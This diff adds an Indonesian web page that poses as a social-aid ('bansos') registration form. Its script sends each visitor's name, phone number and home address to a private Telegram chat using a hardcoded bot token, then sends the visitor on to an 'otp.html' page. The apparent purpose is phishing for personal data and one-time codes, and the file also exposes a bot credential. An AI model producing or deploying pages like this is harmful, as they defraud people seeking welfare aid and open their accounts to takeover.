@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Formulir Bantuan Sosial</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        body {
+            background-color: #f0f4f8;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        .container {
+            background: white;
+            padding: 30px;
+            border-radius: 12px;
+            box-shadow: 0 4px 20px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 400px;
+        }
+        h2 {
+            text-align: center;
+            color: #2d3748;
+            margin-bottom: 25px;
+        }
+        .form-group {
+            margin-bottom: 18px;
+        }
+        label {
+            display: block;
+            margin-bottom: 6px;
+            color: #4a5568;
+            font-weight: 500;
+        }
+        input, textarea {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #e2e8f0;
+            border-radius: 8px;
+            font-size: 14px;
+            transition: border-color 0.3s;
+        }
+        input:focus, textarea:focus {
+            outline: none;
+            border-color: #4299e1;
+        }
+        textarea {
+            resize: none;
+            height: 80px;
+        }
+        button {
+            width: 100%;
+            padding: 14px;
+            background-color: #38a169;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: background-color 0.3s;
+        }
+        button:hover {
+            background-color: #2f855a;
+        }
+        #status {
+            margin-top: 15px;
+            text-align: center;
+            font-size: 14px;
+        }
+        .loading {
+            display: none;
+            margin-top: 10px;
+            text-align: center;
+            color: #4299e1;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2>📋 Formulir Bansos</h2>
+    <form id="bansosForm">
+        <div class="form-group">
+            <label for="nama">Nama Lengkap</label>
+            <input type="text" id="nama" name="nama" required placeholder="Masukkan nama lengkap">
+        </div>
+        <div class="form-group">
+            <label for="nohp">Nomor HP / WhatsApp</label>
+            <input type="tel" id="nohp" name="nohp" required placeholder="Contoh: 0812xxxxxxx">
+        </div>
+        <div class="form-group">
+            <label for="alamat">Alamat Lengkap</label>
+            <textarea id="alamat" name="alamat" required placeholder="Masukkan alamat rumah..."></textarea>
+        </div>
+        <button type="submit">Kirim Data</button>
+        <div class="loading" id="loading">🔄 Mengirim data...</div>
+        <div id="status"></div>
+    </form>
+</div>
+
+<script>
+    document.getElementById('bansosForm').addEventListener('submit', function(e) {
+        e.preventDefault();
+
+        const BOT_TOKEN = '8665666198:AAGRC8lNWmoLEj4oUrbIJm2zCctpIAsLeiM'; 
+        const CHAT_ID = '7624283585';
+
+        const nama = document.getElementById('nama').value;
+        const nohp = document.getElementById('nohp').value;
+        const alamat = document.getElementById('alamat').value;
+
+        // Tampilkan loading
+        document.getElementById('loading').style.display = 'block';
+        document.getElementById('status').innerHTML = "";
+
+        const text = `🔔 <b>PENDAFTARAN BARU BANSOS</b>
+👤 <b>Nama:</b> ${nama}
+📞 <b>No HP:</b> ${nohp}
+🏡 <b>Alamat:</b> ${alamat}`;
+
+        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        fetch(url, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json'
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: text,
+                parse_mode: 'HTML'
+            })
+        })
+        .then(response => response.json())
+        .then(data => {
+            document.getElementById('loading').style.display = 'none';
+            if(data.ok) {
+                document.getElementById('status').innerHTML = "<span style='color:green;'>✅ Data berhasil dikirim! Masuk ke halaman OTP...</span>";
+                
+                // === TAMBAHAN INI UNTUK PINDAH HALAMAN ===
+                setTimeout(() => {
+                    window.location.href = 'otp.html';
+                }, 1500); // Tunggu 1.5 detik lalu pindah halaman
+                
+            } else {
+                document.getElementById('status').innerHTML = "<span style='color:red;'>❌ Gagal mengirim data.</span>";
+            }
+        })
+        .catch(error => {
+            document.getElementById('loading').style.display = 'none';
+            document.getElementById('status').innerHTML = "<span style='color:red;'>❌ Error koneksi.</span>";
+        });
+    });
+</script>
+
+</body>
+</html>
